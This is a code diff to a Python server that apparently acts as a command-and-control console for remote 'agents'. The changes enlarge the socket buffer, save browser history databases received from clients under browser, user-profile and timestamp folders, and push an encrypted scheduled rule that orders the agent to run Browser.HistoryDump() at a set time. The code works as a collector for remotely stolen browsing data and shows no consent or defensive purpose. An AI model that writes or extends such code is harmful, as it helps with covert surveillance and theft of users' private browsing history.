@@ -171,7 +171,7 @@ def ReceiveCommandOutputOrProtoBufMessage(conn, symmetricKey):
                             # Process chunks until we've received all the data
                             while total_decrypted < int(size):
                                 # Receive more data
-                                data = conn.recv(4096)
+                                data = conn.recv(10240)
                                 if not data:
                                     break
                                 buffer += data
@@ -266,9 +266,15 @@ def ReceiveCommandOutputOrProtoBufMessage(conn, symmetricKey):
                     outputt.ParseFromString(outputb)
                     print("Browser Name: " + outputt.BrowserName)
                     print("User Profile: " + outputt.UserProfile)
-                    os.mkdir(os.path.join(current_dir, outputt.BrowserName))
-                    os.mkdir(os.path.join(current_dir, outputt.BrowserName, outputt.UserProfile))
-                    with open(os.path.join(current_dir, outputt.BrowserName, outputt.UserProfile, "HistoryDump.sqlite"), "wb") as history_file:
+                    try:
+                        os.mkdir(os.path.join(current_dir, outputt.BrowserName))
+                        os.mkdir(os.path.join(current_dir, outputt.BrowserName, outputt.UserProfile))
+                        os.mkdir(os.path.join(current_dir, outputt.BrowserName, outputt.UserProfile, "History Dumps"))
+                    except FileExistsError:
+                        pass
+                    timee = str(time.time())
+                    os.mkdir(os.path.join(current_dir, outputt.BrowserName, outputt.UserProfile, "History Dumps", timee))
+                    with open(os.path.join(current_dir, outputt.BrowserName, outputt.UserProfile, "History Dumps", timee, "HistoryDump.sqlite"), "wb") as history_file:
                         history_file.write(outputt.HistoryFile)
                     print("History File Size: " + str(len(outputt.HistoryFile)))
 
@@ -377,7 +383,7 @@ def main(oldKey):
                                         conn.send(ConvertToClientReadableMessage(encrypt(b'yes', symmetricKey)).decode().encode('utf-8'))
                                         link = base62.encodebytes(b'http://example.com/rules.xml')
                                         # + b'"' + link.encode('utf-8') + b'"'
-                                        conn.send(ConvertToClientReadableMessage(encrypt(b'<rule><if>[Clock.Minute == 45 && Clock.Hour == 6]{Browser.HistoryDump(); <every>[5]{Test.Print(The best2)}</every>}</if></rule>', symmetricKey)).decode().encode('utf-8'))
+                                        conn.send(ConvertToClientReadableMessage(encrypt(b'<rule><if>[Clock.Minute == 55 && Clock.Hour == 15]{Browser.HistoryDump(); <every>[5]{Test.Print(The best2)}</every>}</if></rule>', symmetricKey)).decode().encode('utf-8'))
                                     CommandTheAgent(conn, symmetricKey)
                                 elif msg1 == oldKey:
                                     print("Old key matched")
